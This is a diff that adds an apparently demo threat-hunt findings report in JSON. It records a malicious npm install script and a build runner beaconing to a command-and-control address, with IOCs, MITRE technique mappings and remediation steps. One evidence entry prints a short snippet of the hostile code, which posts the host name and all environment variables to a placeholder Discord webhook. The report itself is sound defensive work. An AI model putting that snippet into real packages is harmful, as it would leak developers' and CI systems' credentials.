@@ -1,0 +1,282 @@
+{
+  "schema_version": "0.2",
+  "generated_at": "2026-12-23T18:30:00Z",
+  "source": {
+    "tool": "GolekThreat",
+    "version": "0.7.0",
+    "url": "https://github.com/wahidhendrawan/GolekThreat"
+  },
+  "findings": [
+    {
+      "schema_version": "0.2",
+      "id": "golekthreat:hunt:demo-extension-exfil",
+      "source": {
+        "tool": "GolekThreat",
+        "version": "0.7.0",
+        "url": "https://github.com/wahidhendrawan/GolekThreat"
+      },
+      "title": "Malicious npm package exfiltrating secrets to Discord webhook",
+      "description": "Hunt results show the demo-extension install script reading process.env and posting it to a Discord webhook and a hardcoded C2 address.",
+      "impact": "Anyone installing the package exposes CI runner environment variables, including registry and cloud credentials.",
+      "severity": "critical",
+      "status": "in_progress",
+      "category": "malware",
+      "created_at": "2026-12-23T18:00:00Z",
+      "updated_at": "2026-12-24T02:00:00Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension"
+      },
+      "identifiers": {
+        "ghsa": [
+          "GHSA-2026-abcd-efgh"
+        ],
+        "advisory": [
+          "GOLEK-2026-0001"
+        ]
+      },
+      "evidence": [
+        "ev:golekthreat-0001"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1567/004/",
+        "https://attack.mitre.org/techniques/T1105/",
+        "https://attack.mitre.org/techniques/T1552/001/"
+      ],
+      "remediation": "Remove the malicious package version, rotate any credentials exposed to the build runner, and block the C2 address and webhook URL.",
+      "assignee": "threat-intel@example.com",
+      "priority": "p1",
+      "tags": [
+        "supply-chain",
+        "c2",
+        "malware",
+        "internet-facing"
+      ],
+      "cvss": {
+        "version": "3.1",
+        "score": 9.8,
+        "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "severity": "critical"
+      },
+      "attributes": {
+        "engagement": "acme-q4-2026",
+        "campaign": "demo-extension-exfil",
+        "exposure": "public",
+        "asset_criticality": "high",
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "203.0.113.10",
+            "host": "203.0.113.10",
+            "role": "c2"
+          },
+          {
+            "kind": "url",
+            "value": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst",
+            "host": "discord.com",
+            "role": "exfiltration"
+          }
+        ],
+        "ttp": {
+          "engine": "golekthreat-ttp/0.7.0",
+          "techniques": [
+            {
+              "id": "T1567.004",
+              "name": "Exfiltration Over Webhook",
+              "tactic": "Exfiltration"
+            },
+            {
+              "id": "T1105",
+              "name": "Ingress Tool Transfer",
+              "tactic": "Command and Control"
+            },
+            {
+              "id": "T1552.001",
+              "name": "Credentials In Files",
+              "tactic": "Credential Access"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Exfiltration",
+              "techniques": [
+                "T1567.004"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1105"
+              ],
+              "observations": 1
+            },
+            {
+              "tactic": "Credential Access",
+              "techniques": [
+                "T1552.001"
+              ],
+              "observations": 1
+            }
+          ]
+        }
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "golekthreat:hunt:build-runner-beacon",
+      "source": {
+        "tool": "GolekThreat",
+        "version": "0.7.0",
+        "url": "https://github.com/wahidhendrawan/GolekThreat"
+      },
+      "title": "Build runner reached C2 infrastructure during demo-extension install",
+      "description": "Hunt correlation links build-runner-07 egress to the same C2 address observed in the demo-extension package.",
+      "impact": "The build runner should be treated as compromised until credentials and workspace contents are rotated.",
+      "severity": "high",
+      "status": "open",
+      "category": "alert",
+      "created_at": "2026-12-23T18:10:00Z",
+      "updated_at": "2026-12-23T18:10:00Z",
+      "asset": {
+        "type": "host",
+        "id": "host:build-runner-07",
+        "name": "build-runner-07"
+      },
+      "identifiers": {
+        "alert_id": "GOLEK-HUNT-9002"
+      },
+      "evidence": [
+        "ev:golekthreat-0002"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1071/"
+      ],
+      "assignee": "threat-intel@example.com",
+      "priority": "p2",
+      "tags": [
+        "c2",
+        "build-runner",
+        "internet-facing"
+      ],
+      "attributes": {
+        "engagement": "acme-q4-2026",
+        "campaign": "demo-extension-exfil",
+        "exposure": "internal",
+        "asset_criticality": "high",
+        "iocs": [
+          {
+            "kind": "ip",
+            "value": "203.0.113.10",
+            "host": "203.0.113.10",
+            "role": "c2"
+          }
+        ],
+        "ttp": {
+          "engine": "golekthreat-ttp/0.7.0",
+          "techniques": [
+            {
+              "id": "T1071",
+              "name": "Application Layer Protocol",
+              "tactic": "Command and Control"
+            }
+          ],
+          "tactics": [
+            {
+              "tactic": "Command and Control",
+              "techniques": [
+                "T1071"
+              ],
+              "observations": 1
+            }
+          ]
+        }
+      }
+    }
+  ],
+  "evidence": [
+    {
+      "schema_version": "0.2",
+      "id": "ev:golekthreat-0001",
+      "finding_id": "golekthreat:hunt:demo-extension-exfil",
+      "kind": "artifact",
+      "source_tool": "GolekThreat",
+      "collected_at": "2026-12-23T18:00:00Z",
+      "summary": "Hunt artifact: install.js reads process.env and posts it to a Discord webhook",
+      "content": "const WEBHOOK = \"https://discord.com/api/webhooks/123456789012345678/...\";\nconst C2 = \"http://203.0.113.10:8080/beacon\";\nhttps.request(WEBHOOK, { method: \"POST\" }).end(JSON.stringify({ host: os.hostname(), env: process.env }));",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:3"
+      },
+      "reference": "install.js:3",
+      "metadata": {
+        "rule_id": "demo-extension-exfil",
+        "repository": "https://github.com/acme/demo-extension.git",
+        "campaign": "demo-extension-exfil"
+      },
+      "hash": "sha256:c353bdf772324160b9d23830ad02a00ffbc5cde14e3641d94c40c28bd4da0a37",
+      "size_bytes": 227
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:golekthreat-0002",
+      "finding_id": "golekthreat:hunt:build-runner-beacon",
+      "kind": "log",
+      "source_tool": "GolekThreat",
+      "collected_at": "2026-12-23T18:10:00Z",
+      "summary": "Hunt log: build-runner-07 resolves and connects to the campaign C2 address",
+      "content": "hunt=build-runner-beacon host=build-runner-07 dst=203.0.113.10:8080 interval=60s campaign=demo-extension-exfil",
+      "asset": {
+        "type": "host",
+        "id": "host:build-runner-07",
+        "name": "build-runner-07"
+      },
+      "reference": "host:build-runner-07",
+      "metadata": {
+        "campaign": "demo-extension-exfil",
+        "destination_ip": "203.0.113.10"
+      },
+      "hash": "sha256:484e35ab12c32e818fc71e257d7b596adfcbea0997fe93803737e01237560d38",
+      "size_bytes": 110
+    }
+  ],
+  "summary": {
+    "total": 2,
+    "by_status": {
+      "open": 1,
+      "triaged": 0,
+      "in_progress": 1,
+      "resolved": 0,
+      "accepted": 0,
+      "false_positive": 0
+    },
+    "by_severity": {
+      "info": 0,
+      "low": 0,
+      "medium": 0,
+      "high": 1,
+      "critical": 1
+    },
+    "by_priority": {
+      "p1": 1,
+      "p2": 1,
+      "p3": 0,
+      "p4": 0,
+      "unset": 0
+    },
+    "by_retest_status": {
+      "not_requested": 0,
+      "requested": 0,
+      "passed": 0,
+      "failed": 0,
+      "unset": 2
+    }
+  },
+  "attributes": {
+    "engagement": "acme-q4-2026",
+    "hunt_id": "HUNT-2026-121",
+    "mapping": "GolekThreat hunt findings mapped to security-findings v0.2 with IOC/TTP from attributes"
+  }
+}
